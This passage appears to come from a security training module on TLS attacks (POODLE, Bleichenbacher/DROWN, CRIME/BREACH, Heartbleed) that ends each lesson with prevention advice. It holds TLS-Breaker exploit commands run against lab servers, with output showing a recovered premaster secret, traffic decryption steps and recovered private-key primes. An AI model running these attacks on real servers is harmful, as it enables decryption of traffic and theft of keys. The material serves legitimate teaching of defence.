+<p>We can use the tool <a href="https://github.com/tls-attacker/TLS-Breaker" target="_blank" rel="noopener noreferrer">TLS-Breaker</a> to execute a POODLE attack if a target web server supports SSL 3.0. TLS-Breaker is a collection of exploits for various TLS attacks. It requires Java to run. We can install it using the following commands:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo apt install maven
+git clone https://github.com/tls-attacker/TLS-Breaker
+cd TLS-Breaker/
+mvn clean install -DskipTests=true
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+      <p class="mb-0">Note: <code>TLS-Breaker</code> requires <a href="https://github.com/tls-attacker/TLS-Breaker/wiki/1.-TLS_Breaker-Configuration#pre-requisites" target="_blank" rel="noopener noreferrer">JDK 11</a>. On Pwnbox, use the <code>update-alternatives --list java</code> command to obtain the path to Java version 11.</p>
+    </div>
+</div>
+<p>We can then run the POODLE detection tool like so:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">java -jar apps/poodle-1.0.1.jar -h
+</code></pre></div><p>Let's examine an example of a web server potentially vulnerable to POODLE. We can specify the IP and port using the <code>-connect</code> flag:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">java -jar apps/poodle-1.0.1.jar -connect 127.0.0.1:30001
+
+ Server started on port 8001
+23:14:08 [main] INFO : ClientTcpTransportHandler - Connection established from ports 41918 -&gt; 30001
+23:14:09 [main] INFO : WorkflowExecutor - Connecting to 127.0.0.1:30001
+23:14:09 [main] INFO : ClientTcpTransportHandler - Connection established from ports 41952 -&gt; 30001
+23:14:09 [main] INFO : SendAction - Sending messages (127.0.0.1:30001): CLIENT_HELLO, 
+23:14:09 [main] INFO : ReceiveAction - Received Messages (127.0.0.1:30001): SERVER_HELLO, CERTIFICATE, SERVER_HELLO_DONE, 
+23:14:09 [main] INFO : Attacker - Vulnerability status: VULNERABILITY_POSSIBLE
+</code></pre></div><p>On the other hand, if a web server is not vulnerable, we get the following output:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">java -jar apps/poodle-1.0.1.jar -connect 127.0.0.1:443
+
+ Server started on port 8001
+23:15:48 [main] INFO : ClientTcpTransportHandler - Connection established from ports 53412 -&gt; 443
+23:15:48 [main] INFO : WorkflowExecutor - Connecting to 127.0.0.1:443
+23:15:48 [main] INFO : ClientTcpTransportHandler - Connection established from ports 53414 -&gt; 443
+23:15:48 [main] INFO : SendAction - Sending messages (127.0.0.1:443): CLIENT_HELLO, 
+23:15:48 [main] INFO : ReceiveAction - Received Messages (127.0.0.1:443): Alert(FATAL,HANDSHAKE_FAILURE), 
+23:15:48 [main] INFO : Attacker - Vulnerability status: NOT_VULNERABLE
+</code></pre></div><p>For more details on how to exploit a POODLE attack, check out the wiki of the TLS-Breaker project  <a href="https://github.com/tls-attacker/TLS-Breaker/wiki/Poodle-Attack" target="_blank" rel="noopener noreferrer">here</a>.</p>
+<p>For detecting vulnerable services, we can also use <code>nmap</code> scripts:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">nmap -p 443 --script ssl-poodle,ssl-heartbleed 127.0.0.1
+</code></pre></div><h4>Prevention</h4>
+<p>POODLE and BEAST can be prevented by disabling deprecated SSL and TLS versions as both vulnerabilities were fixed in newer TLS versions. Even if a web server supports newer TLS versions, a client might be able to force the use of SSL 3.0 or TLS 1.0 by manipulating handshake messages. Therefore, deprecated and vulnerable TLS versions should be completely disabled and not supported, even for legacy reasons.</p>
+<p>For instance, disabling all TLS versions except for <code>TLS 1.2</code> and <code>TLS 1.3</code> in the Apache2 web server can be achieved using the following directive:</p>
+<div class="code-block"><div class="code-head"><span>bash</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-bash">SSLProtocol <span class="hljs-attr">-all</span> +TLSv1.2 +TLSv1.3
+</code></pre></div></div></section>
+<section class="lesson" id="section-7" data-section="7"><div class="lesson-kicker">Bagian 07</div><h1>Bleichenbacher &amp; DROWN<a class="anchor" href="#section-7" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>In addition to the previously discussed attacks that target padding in symmetric encryption algorithms, some attacks also target the asymmetric encryption algorithm RSA.</p>
+<hr>
+<h2 id="section-7-h2-1" class="anchored">Bleichenbacher Attack</h2>
+<p><a href="https://archiv.infsec.ethz.ch/education/fs08/secsem/bleichenbacher98.pdf" target="_blank" rel="noopener noreferrer">Bleichenbacher attacks</a> are a type of attack targeting <code>PKCS#1 v1.5</code> padding, which is often combined with RSA encryption to ensure that the encryption is non-deterministic. This means that encrypting the same plaintext twice yields different ciphertexts, a property that can be achieved by adding random padding before encryption.</p>
+<p>This attack works by sending numerous adapted ciphertexts to the web server. The web server decrypts these ciphertexts and verifies the PKCS#1 padding. If the web server leaks whether the padding was valid, an attacker can deduce information about the original unmodified plaintext. By repeating these steps many times, an attacker eventually obtains enough information about the plaintext to fully reconstruct it.</p>
+<p>In the context of TLS 1.2, Bleichenbacher attacks only work when a cipher suite that uses RSA as the key exchange algorithm is chosen. Furthermore, a flaw in the web server is required that reveals whether the PKCS#1 padding was valid. This can either be a verbose error message or a timing side channel. If these conditions are met, a Bleichenbacher attack can result in the complete leakage of the session key, allowing an attacker to decrypt the entire communication.</p>
+<hr>
+<h2 id="section-7-h2-2" class="anchored">DROWN Attack</h2>
+<p><a href="https://drownattack.com/" target="_blank" rel="noopener noreferrer">Decrypting RSA with Obsolete and Weakened eNcryption (DROWN)</a> is a specific type of Bleichenbacher attack that exploits a vulnerability in SSL 2.0. To successfully execute this attack, an attacker needs to intercept a large number of connections. Afterward, the attacker conducts a Bleichenbacher attack against an SSL 2.0 server that uses specifically crafted handshake messages. In particular, SSL 2.0 utilizes export encryption algorithms that are intentionally weak to comply with 1990s-era US government regulations. However, since the introduction of SSL 2.0, hardware has improved significantly, making it possible to break these weak encryption algorithms even without the vast resources of government agencies. Additionally, DROWN exploits bugs in older OpenSSL implementations, enabling an attacker to break the encryption even faster.</p>
+<p>However, DROWN targets SSL 2.0 specifically, which has been deprecated for a long time. Web servers should no longer support SSL 2.0; however, stumbling upon an improperly configured web server with SSL 2.0 enabled may still occur occasionally in a real-world engagement.</p>
+<hr>
+<h2 id="section-7-h2-3" class="anchored">Tools</h2>
+<p>To execute a Bleichenbacher attack, we can again use the <code>TLS-Breaker</code> tool collection. We can run the Bleichenbacher detection tool like so:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">java -jar apps/bleichenbacher-1.0.1.jar -h
+</code></pre></div><p>The tool can extract server information from a PCAP file and test the servers for a Bleichenbacher vulnerability. We can pass the path to a pcap file with the <code>-pcap</code> flag. Alternatively, we could also specify a target server explicitly with the <code>-connect</code> flag:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">java -jar apps/bleichenbacher-1.0.1.jar -pcap ./bleichenbacher.pcap
+
+&lt;SNIP&gt;
+Found 1 servers from the pcap file.
+┌─────────────┬─────────────┬────────┬─────────────┐
+│Server Number│Host Address │Hostname│Session Count│
+├─────────────┼─────────────┼────────┼─────────────┤
+│            1│127.0.0.1:443│-       │            2│
+└─────────────┴─────────────┴────────┴─────────────┘
+Do you want to check the vulnerability of the server? (y/n):
+y
+
+&lt;SNIP&gt;
+Found a behavior difference within the responses. The server could be vulnerable.
+The server responds with a different number of protocol messages.
+Vulnerable:true
+Server 127.0.0.1:443 is vulnerable.
+</code></pre></div><p>We can execute the attack to obtain the premaster secret by passing the <code>-executeAttack</code> flag. Executing the attack can take some time:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">java -jar apps/bleichenbacher-1.0.1.jar -pcap ./bleichenbacher.pcap -executeAttack
+
+&lt;SNIP&gt;
+09:35:56 [main] INFO : Bleichenbacher - ====&gt; Solution found!
+ 
+02 14 C0 45 01 95 02 4E  E2 D0 BA 68 2B D9 2B 0A
+CD 4E 83 7A 8A BC 60 EE  56 A6 4D 6F 48 FE 2D 51
+1C 6A A3 CF E4 14 76 3A  AB DA 7F 4A 41 FB FE 70
+D1 02 C5 68 38 55 09 96  5F 43 CC B1 86 25 AD 75
+EF AB 27 E7 9C BA DB 9C  DE B5 5D CF E0 92 A1 B7
+31 C5 25 9C E6 42 71 E9  AE E5 34 83 C4 38 BA 71
+5D D9 6E C6 E5 69 49 C8  4B 29 0D 71 EE 70 12 66
+8E 6F DD 71 6E 4E E3 26  1D 1A 98 53 D4 04 6B D7
+56 98 42 71 72 2F 74 94  D1 96 27 19 EB A9 A2 BD
+E8 6D 1C 3E 83 A6 32 54  64 C4 7D ED B7 E3 25 F2
+B5 6D 73 37 76 51 2E EC  F5 2F 9B 25 AB 2D AD 27
+E3 42 FE D1 72 0E A9 F3  C8 CC 54 8D DC A4 52 03
+D1 2E B7 0D 8D 5B A8 C6  54 F5 30 6F 1F 75 00 03
+03 46 E1 07 5D 56 F3 82  82 AE AC F9 E9 FA 02 7F
+22 BB FB E4 A8 EC CA EF  E3 9E 5B 55 D9 4F FC 38
+52 D6 AE 62 54 77 53 01  B7 19 D2 D5 E0 43 A8
+09:35:56 [main] INFO : Bleichenbacher - // Total # of queries so far: 20417
+214c0450195024ee2d0ba682bd92b0acd4e837a8abc60ee56a64d6f48fe2d511c6aa3cfe414763aabda7f4a41fbfe70d102c568385509965f43ccb18625ad75efab27e79cbadb9cdeb55dcfe092a1b731c5259ce64271e9aee53483c438ba715dd96ec6e56949c84b290d71ee7012668e6fdd716e4ee3261d1a9853d4046bd756984271722f7494d1962719eba9a2bde86d1c3e83a6325464c47dedb7e325f2b56d733776512eecf52f9b25ab2dad27e342fed1720ea9f3c8cc548ddca45203d12eb70d8d5ba8c654f5306f1f7500030346e1075d56f38282aeacf9e9fa027f22bbfbe4a8eccaefe39e5b55d94ffc3852d6ae6254775301b719d2d5e043a8
+</code></pre></div><p>The tool gives us the padded premaster secret. We have to remove the padding to obtain the unpadded premaster secret. The premaster secret is always the final 48 bytes. Its first two bytes are the TLS version the client offered, which is <code>0x0303</code> for TLS1.2 in this case. We can use this as a sanity check to confirm that the extraction of the premaster secret succeeded:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">echo -n 21[...]a8 | tail -c 96
+
+030346e1075d56f38282aeacf9e9fa027f22bbfbe4a8eccaefe39e5b55d94ffc3852d6ae6254775301b719d2d5e043a8
+</code></pre></div><p>After obtaining the premaster secret, we can decrypt the entire communication in Wireshark. To do so, we have to open the pcap file in Wireshark and extract the client's random nonce. It can be found in the <code>ClientHello</code> message in the <code>Random</code> field. We can copy the value by right-clicking the field and selecting <code>Copy -&gt; as a Hex Stream</code>:</p>
+<p><img class="md-image" src="../../assets/media/26/26316e579d1b9b1a.webp" alt="Handshake Protocol: Client Hello details. Version: TLS 1.2, length 508. Includes random value and session ID with lengths." width="1088" height="133" loading="lazy" decoding="async" data-full="../../assets/media/26/26316e579d1b9b1a.webp" data-caption="Handshake Protocol: Client Hello details. Version: TLS 1.2, length 508. Includes random value and session ID with lengths."></p>
+<p>Now that we know the client's random and premaster secret, we can create a key file. This file has the following format:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">PMS_CLIENT_RANDOM &lt;client_random&gt; &lt;premaster_secret&gt;
+</code></pre></div><p>So, our example key file looks like this:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">PMS_CLIENT_RANDOM fa372f5ada56e73ac55da8ab64abe6e544942a86a399b688728480006591e31d 030346e1075d56f38282aeacf9e9fa027f22bbfbe4a8eccaefe39e5b55d94ffc3852d6ae6254775301b719d2d5e043a8
+</code></pre></div><p>Without the key file, we can only see encrypted data in Wireshark:</p>
+<p><img class="md-image" src="../../assets/media/fc/fc16f914384a5298.webp" alt="Network packet capture showing TLSv1.2 protocol communication between 127.0.0.1 addresses. Includes &quot;Client Hello,&quot; &quot;Server Hello,&quot; &quot;Certificate,&quot; &quot;Client Key Exchange,&quot; &quot;Application Data,&quot; and &quot;Encrypted Alert.&quot;" width="1425" height="252" loading="lazy" decoding="async" data-full="../../assets/media/fc/fc16f914384a5298.webp" data-caption="Network packet capture showing TLSv1.2 protocol communication between 127.0.0.1 addresses. Includes &quot;Client Hello,&quot; &quot;Server Hello,&quot; &quot;Certificate,&quot; &quot;Client Key Exchange,&quot; &quot;Application Data,&quot; and &quot;Encrypted Alert.&quot;"></p>
+<p>We can then tell Wireshark to use this key file to decrypt the TLS traffic. This can be done via <code>Edit -&gt; Preferences -&gt; Protocols -&gt; TLS</code> and specifying the path to the key file under <code>(Pre)-Master-Secret log filename</code>. After doing so, we can now see the decrypted HTTP traffic:</p>
+<p><img class="md-image" src="../../assets/media/bd/bd31ce64ea55ae61.webp" alt="Network packet capture showing TLSv1.2 and HTTP communication between 127.0.0.1 addresses. Includes &quot;Client Hello,&quot; &quot;Server Hello,&quot; &quot;Certificate,&quot; &quot;GET / HTTP/1.1,&quot; &quot;200 OK,&quot; and &quot;Alert&quot; messages." width="1420" height="256" loading="lazy" decoding="async" data-full="../../assets/media/bd/bd31ce64ea55ae61.webp" data-caption="Network packet capture showing TLSv1.2 and HTTP communication between 127.0.0.1 addresses. Includes &quot;Client Hello,&quot; &quot;Server Hello,&quot; &quot;Certificate,&quot; &quot;GET / HTTP/1.1,&quot; &quot;200 OK,&quot; and &quot;Alert&quot; messages."></p>
+<hr>
+<h2 id="section-7-h2-4" class="anchored">Prevention</h2>
+<p>DROWN can be prevented by disabling SSL 2.0. Most up-to-date operating systems today come with crypto libraries that do not support SSL 2.0 by default. Therefore, finding web servers vulnerable to DROWN in the wild is very rare. Bleichenbacher attacks can be prevented by not revealing padding information to the TLS client. Vulnerable web servers have received patches, so keeping web servers up to date is sufficient to protect against a plain Bleichenbacher attack.</p>
+</div></section>
+<section class="lesson" id="section-8" data-section="8"><div class="lesson-kicker">Bagian 08</div><h1>Intro to Compression<a class="anchor" href="#section-8" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>Compression can be used to reduce data size, which is particularly important during transmission, as reduced size enables communication over connections with limited strength and speeds up the process.</p>
+<hr>
+<h2 id="section-8-h2-1" class="anchored">HTTP Compression</h2>
+<p>Compression can be applied at the application layer level. In a web context, this means applying compression at the HTTP level. More specifically, HTTP responses can be compressed by the web server. This is indicated by the <code>Content-Encoding</code> HTTP header. This header can be set to <code>gzip</code>, <code>br</code>, <code>zstd</code>, <code>deflate</code>, or the historical <code>compress</code> to inform the web browser of the compression method used to compress the data. The web browser is then able to unpack the compressed data and display the web page correctly.</p>
+<p>If compression is applied at the HTTP level, the compressed response looks similar to this:</p>
+<p><img class="md-image" src="../../assets/media/15/15d2ad6969112857.webp" alt="HTTP request and response details. Request: GET / HTTP/1.1, host 127.0.0.1, user-agent details. Response: HTTP/1.1 200 OK, server Apache/2.4.54, content type text/html, and encoded content." width="1600" height="524" loading="lazy" decoding="async" data-full="../../assets/media/15/15d2ad6969112857.webp" data-caption="HTTP request and response details. Request: GET / HTTP/1.1, host 127.0.0.1, user-agent details. Response: HTTP/1.1 200 OK, server Apache/2.4.54, content type text/html, and encoded content."></p>
+<p>Since the compression is applied only to the HTTP body, all headers are transmitted uncompressed and in their original state. This holds for <code>HTTP/1.1</code>. In <code>HTTP/2</code>, headers are compressed using <code>HPACK</code>.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> Most proxies like Burp automatically detect compressed responses and unpack the response by default. To view the compressed response, this option must be disabled.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-8-h2-2" class="anchored">TLS Compression</h2>
+<p>Instead of applying compression at the application layer level, it can also be applied at the TLS level. This means that not only the application-layer payload but all application-layer data is compressed. In a web context, this means that the whole response is compressed, including all HTTP headers.</p>
+<p>Since the compression is applied at the TLS level, it is completely transparent to any web server or web proxy, such that we cannot detect it in Burp. However, whether TLS compression is used is negotiated during the TLS handshake.</p>
+<p>We can see the compression methods supported by the client in the <code>ClientHello</code> message in the <code>Compression Methods</code> Field:</p>
+<p><img class="md-image" src="../../assets/media/14/14960e3149fa39f3.webp" alt="Handshake Protocol: Client Hello details. Version: TLS 1.2, length 842. Includes random value, session ID, cipher suites, and compression method null." width="988" height="159" loading="lazy" decoding="async" data-full="../../assets/media/14/14960e3149fa39f3.webp" data-caption="Handshake Protocol: Client Hello details. Version: TLS 1.2, length 842. Includes random value, session ID, cipher suites, and compression method null."></p>
+<p>The compression method is then chosen by the server in the <code>ServerHello</code> message:</p>
+<p><img class="md-image" src="../../assets/media/e0/e08474cedf4690ff.webp" alt="Handshake Protocol: Server Hello details. Version: TLS 1.2, length 77. Includes random value, session ID, cipher suite TLS_RSA_WITH_AES_128_CBC_SHA, and compression method null." width="924" height="126" loading="lazy" decoding="async" data-full="../../assets/media/e0/e08474cedf4690ff.webp" data-caption="Handshake Protocol: Server Hello details. Version: TLS 1.2, length 77. Includes random value, session ID, cipher suite TLS_RSA_WITH_AES_128_CBC_SHA, and compression method null."></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0"><b>Note:</b> TLS compression is obsolete and has been completely removed in TLS 1.3.</p>
+    </div>
+</div>
+<hr>
+<h2 id="section-8-h2-3" class="anchored">Example: LZ77</h2>
+<p>As an example of how compression works, let's explore the LZ77 algorithm. LZ77 works by maintaining a dictionary of recently encountered character strings and replacing repeated sequences with a reference to their first occurrence. As a simplified example, consider the following sentence: <code>I like HackTheBox's HackTheBox Academy</code>, which would be compressed as <code>I like HackTheBox's &lt;13,10&gt; Academy</code>. We can see that the second occurrence of <code>HackTheBox</code> has been replaced with a back reference of two numbers, the back pointer and the length. To unpack the original sentence, we follow the back pointer by moving backward 13 characters and replacing the reference with the following 10 characters, resulting in the word <code>HackTheBox</code>.</p>
+<p>It is essential to understand that LZ77 employs a sliding window that considers only a recent history of words for compression and does not operate on the text as a whole. This is important for the upcoming compression attacks.</p>
+</div></section>
+<section class="lesson" id="section-9" data-section="9"><div class="lesson-kicker">Bagian 09</div><h1>CRIME &amp; BREACH<a class="anchor" href="#section-9" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>CRIME and BREACH are two attacks exploiting compression.</p>
+<hr>
+<h2 id="section-9-h2-1" class="anchored">CRIME</h2>
+<p><a href="https://blog.qualys.com/product-tech/2012/09/14/crime-information-leakage-attack-against-ssltls" target="_blank" rel="noopener noreferrer">Compression Ratio Info-leak Made Easy (CRIME)</a> is a compression-based attack that targets TLS compression. As such, it can target sensitive information present in the HTTP body and HTTP headers, such as session cookies. To successfully exploit CRIME, an attacker needs to be able to intercept traffic from the victim and force the victim to adjust the request parameters slightly, for instance, via malicious JavaScript code. The attacker also needs to know the name of the session cookie and the length of its value.</p>
+<p>Let's look at an example to illustrate how the attack works. For our example, we make the following assumptions:</p>
+<ul>
+<li>Let's assume the session cookie is called <code>sess</code> and has a length of 6 characters. The victim's session cookie's value is <code>abcdef</code></li>
+<li>Our target website is called <code>crime.local</code> and we are attacking the path <code>/crime.html</code></li>
+<li>A sliding-window compression algorithm is used that works similarly to LZ77, as discussed in the previous section</li>
+</ul>
+<p>The attacker then forces the victim to request the target website, but appends an extra HTTP parameter to the URL with the same name as the session cookie and an arbitrary value of the correct length. An exemplary request could look like this:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/crime.html?sess=XXXXXX</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>crime.local
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>sess=abcdef
+</code></pre></div><p>This request is now compressed using a sliding-window compression algorithm, meaning that the <code>sess=</code> string present in the <code>Cookie</code> Header is replaced with a back-reference to the <code>sess=</code> string appended by the attacker to the query string. The compressed data is then encrypted. Since the attacker can intercept the ciphertext, he can determine its size.</p>
+<p>In the second step, the attacker slightly changes the query parameter to brute-force the session cookie value, character by character, from left to right. So, the subsequent request might look like this:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/crime.html?sess=aXXXXX</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>crime.local
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>sess=abcdef
+</code></pre></div><p>In this case, the compression algorithm can now replace the string <code>sess=a</code> with a back-reference, since the additional character is the same in both the cookie's value and the query string. This means the resulting compressed data is smaller, potentially resulting in a smaller ciphertext. The attacker notices the smaller ciphertext and knows that the current character is correct. He can therefore move on to guessing the next character:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/crime.html?sess=aaXXXX</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>crime.local
+<span class="hljs-attribute">Cookie</span><span class="hljs-punctuation">: </span>sess=abcdef
+</code></pre></div><p>The attacker can apply this technique recursively to brute-force all characters of the cookie, thereby leaking the session cookie. Depending on the session cookie's length, multiple requests are required to perform this attack.</p>
+<hr>
+<h2 id="section-9-h2-2" class="anchored">BREACH</h2>
+<p><a href="https://breachattack.com/" target="_blank" rel="noopener noreferrer">Browser Reconnaissance and Exfiltration via Adaptive Compression of Hypertext (BREACH)</a> is a variant of CRIME that targets HTTP-level compression. Since HTTP-level compression in <code>HTTP/1.1</code> can only compress the HTTP body, BREACH is unable to target session cookies transmitted in HTTP headers. Therefore, potential targets of BREACH are sensitive information contained in the HTTP body, such as CSRF tokens.</p>
+<p>Conceptually, BREACH works identically to CRIME, with the slight difference that the web server's response must contain a reflected value in the body for the attack to succeed, because the attacker cannot simply adjust the query string, since it is not part of the HTTP body.</p>
+<hr>
+<h2 id="section-9-h2-3" class="anchored">Prevention</h2>
+<p>The simplest countermeasure to prevent CRIME attacks is to disable TLS-level compression. Alternatively, compression algorithms that do not fulfill the requirements needed for the successful exploitation of CRIME can be used to mitigate this attack. As of today, up-to-date web servers and libraries are not vulnerable to CRIME as patches have been applied.</p>
+<p>Similarly, the most straightforward countermeasure to prevent BREACH attacks is to disable HTTP-level compression.</p>
+</div></section>
+<section class="lesson" id="section-10" data-section="10"><div class="lesson-kicker">Bagian 10</div><h1>Heartbleed Bug<a class="anchor" href="#section-10" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>The <a href="https://heartbleed.com/" target="_blank" rel="noopener noreferrer">Heartbleed Bug</a> (<code>CVE-2014-0160</code>) is an example of an implementation flaw in a library that provides cryptographic algorithms for TLS, resulting in a high-impact vulnerability affecting a vast number of TLS servers.</p>
+<hr>
+<h2 id="section-10-h2-1" class="anchored">The Heartbleed Bug</h2>
+<p>The base functionality of TLS can be extended with a multitude of extensions. One such extension is the <code>Heartbeat</code> extension. The heartbeat extension implements a check to see whether the current TLS connection is still alive. More specifically, the client sends a <code>Heartbeat Request</code> message to the server, and the server responds. If the client receives the expected response, he knows that the server is still there and the connection is still alive.</p>
+<p>The Heartbeat Request message consists of an arbitrary payload chosen by the client, along with the payload length. The server then copies the payload into memory and sends the response. So, in normal usage, the client might send <code>("HackTheBox", 10)</code> to the server, which then replies with <code>"HackTheBox"</code>.</p>
+<p>However, a bug existed in certain OpenSSL versions that implement the heartbeat extension, which failed to validate the length sent by the client. That means, a malicious client could send a small payload with a large length field, and the server would read data from its memory far beyond the end of the payload sent in the heartbeat message. For instance, an attacker might send the following heartbeat message: <code>("HackTheBox", 1024)</code>. The server would then respond with 1024 bytes of data, starting at the location where <code>"HackTheBox"</code> was stored in the server's memory, which leaks the server's memory to the client. As it turns out, this memory might contain the server's private key, leading to a complete compromise.</p>
+<p>Since the heartbeat extension was enabled by default in the vulnerable OpenSSL versions, a massive number of servers were affected by this bug, making it very serious at the time.</p>
+<hr>
+<h2 id="section-10-h2-2" class="anchored">Tools &amp; Prevention</h2>
+<p>To exploit the Heartbleed Bug, we can again use the <code>TLS-Breaker</code> tool collection. We can run the Heartbleed detection tool like so:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">java -jar apps/heartbleed-1.0.1.jar -h
+</code></pre></div><p>To identify a vulnerable server, we can pass the IP address and port using the <code>-connect</code> flag. A vulnerable server looks like this:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">java -jar apps/heartbleed-1.0.1.jar -connect 127.0.0.1:443
+
+14:04:52 [main] INFO : ClientTcpTransportHandler - Connection established from ports 50290 -&gt; 443
+14:04:52 [main] INFO : WorkflowExecutor - Connecting to 127.0.0.1:443
+14:04:52 [main] INFO : ClientTcpTransportHandler - Connection established from ports 50306 -&gt; 443
+14:04:52 [main] INFO : SendAction - Sending messages (client): CLIENT_HELLO, 
+14:04:52 [main] INFO : ReceiveTillAction - Received Messages (client): SERVER_HELLO, CERTIFICATE, ECDHE_SERVER_KEY_EXCHANGE, SERVER_HELLO_DONE, 
+14:04:52 [main] INFO : SendDynamicClientKeyExchangeAction - Sending Dynamic Key Exchange (client): ECDH_CLIENT_KEY_EXCHANGE, 
+14:04:52 [main] INFO : SendAction - Sending messages (client): CHANGE_CIPHER_SPEC, FINISHED, 
+14:04:52 [main] INFO : ReceiveAction - Received Messages (client): NewSessionTicket, CHANGE_CIPHER_SPEC, FINISHED, 
+14:04:52 [main] INFO : SendAction - Sending messages (client): HEARTBEAT, 
+14:04:54 [main] WARN : ReceiveMessageHelper - Could not receive more Records after ParserException - Parsing will fail
+14:04:54 [main] WARN : ReceiveMessageHelper - Could not parse Message as a CorrectMessage
+14:04:54 [main] WARN : ReceiveMessageHelper - Could not parse Message as a CorrectMessage
+14:04:54 [main] INFO : ReceiveAction - Received Messages (client): UNKNOWN_MESSAGE, HEARTBEAT, HEARTBEAT, HEARTBEAT, UNKNOWN_MESSAGE, 
+14:04:54 [main] INFO : HeartbleedAttacker - Vulnerable. The server responds with a heartbeat message, although the client heartbeat message contains an invalid Length value
+14:04:54 [main] INFO : Attacker - Vulnerability status: VULNERABLE
+</code></pre></div><p>If a server is vulnerable, we can execute the attack to potentially retrieve the server's private key with the <code>-executeAttack</code> flag. It might make sense to increase the number of heartbeat messages sent with the <code>-heartbeats</code> flag. The tool automatically parses the dumped memory to retrieve the private key. Since the attack is not deterministic, it might be necessary to execute the attack multiple times for it to be successful:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">java -jar apps/heartbleed-1.0.1.jar -connect 127.0.0.1:443 -executeAttack -heartbeats 10
+
+&lt;SNIP&gt;
+
+14:08:06 [main] INFO : HeartbleedAttacker - Prime found!
+14:08:06 [main] INFO : HeartbleedAttacker - prime = 138866200437480787133930049744069974606812802444803352675811948587371053684539814119118836631172956605925289638951949511953279399653995160175263273306939560185389009715525288849417218863513613355923931846220909408574261175728746905860940035239178683224848860217455818531522986412928578052409904184896622723843
+14:08:06 [main] INFO : HeartbleedAttacker - Calculated values:
+14:08:06 [main] INFO : HeartbleedAttacker - p = 138866200437480787133930049744069974606812802444803352675811948587371053684539814119118836631172956605925289638951949511953279399653995160175263273306939560185389009715525288849417218863513613355923931846220909408574261175728746905860940035239178683224848860217455818531522986412928578052409904184896622723843
+14:08:06 [main] INFO : HeartbleedAttacker - q = 136690192507231430111637323901426576885920897832706543756714994456952627394763359080038533987434606703453856818247354652300979569056924180599674831142271765923999473224100296160536014207384344623936095054615904056843166655954703022044705375767508334013778530118819683465877541013460546656781639216627269503219
+14:08:06 [main] INFO : HeartbleedAttacker - phi = 18981647670547034231720684466754883987173383918913375628854000778181419949416003148871336061999935853734569224941856002549195228999169955980218873514237122232901330355106913794387764659966538735648519040222345160150925008863130063483216154080567177470490396579356519290912902354141136933039264833216145668349545191037200066416105053242918638613319409035015161466775645389858042304432549001661599177251768344892644424435285751066701324945968406135536147739384186086324137050950266639420220546619829499917362097598993992149973145609182607074861589938804570921258237380864172364589630618273058365026729142542341344323556
